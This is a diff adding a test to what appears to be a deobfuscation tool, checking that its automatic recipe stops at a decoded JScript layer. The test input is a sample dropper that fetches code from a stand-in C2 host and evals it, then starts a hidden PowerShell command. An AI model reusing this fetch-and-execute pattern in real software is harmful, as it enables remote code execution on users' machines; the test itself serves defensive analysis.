@@ -297,6 +297,25 @@ test('Auto lays an onion down as ordinary steps that reproduce each layer', asyn
   assert.notEqual(out(await R.run(r), 1), out(res, 1));
 });
 
+test('Auto stops at a script an evaluator resolved, not at the deepest layer under it', async () => {
+  // Hex of gzip of a JScript dropper whose URL only the evaluator reads,
+  // and which starts a PowerShell command: the deepest layer is that
+  // command (`Start-Sleep 1`), the URL is in the JScript layer.
+  const js = [
+    "var cp = require('child_process');",
+    "function k(h) { var o = ''; for (var i = 0; i < h.length; i += 2) o += String.fromCharCode(parseInt(h.substr(i, 2), 16)); return o; }",
+    "var u = k('" + Buffer.from('https://c2.example.invalid/next').toString('hex') + "');",
+    "require('https').get(u, function (r) { var d = ''; r.on('data', function (x) { d += x; }); r.on('end', function () { eval(d); }); });",
+    "cp.exec(k('" + Buffer.from('powershell -nop -w hidden').toString('hex') + "') + ' -c \"Start-Sleep 1\"');",
+  ].join('\n');
+  const src = require('node:zlib').gzipSync(Buffer.from(js)).toString('hex');
+  const a = await R.auto(T(src));
+  assert.equal(a.steps.map(s => s.op).join(), 'from-hex,inflate,deob-js', a.message);
+  const res = await R.run(recipe(src, a.steps));
+  assert.match(out(res, 2), /var u = 'https:\/\/c2\.example\.invalid\/next';/);
+  assert.match(a.message, /run Auto again/);
+});
+
 test('Auto: spans side by side become one "decode every span in place" step; nothing left says so', async () => {
   const b = (s) => Buffer.from(s).toString('base64');
   const src = 'a = "' + b('http://one.example.invalid/first-stage-payload') + '"\nb = "' + b('http://two.example.invalid/second-stage-payload') + '"\n';
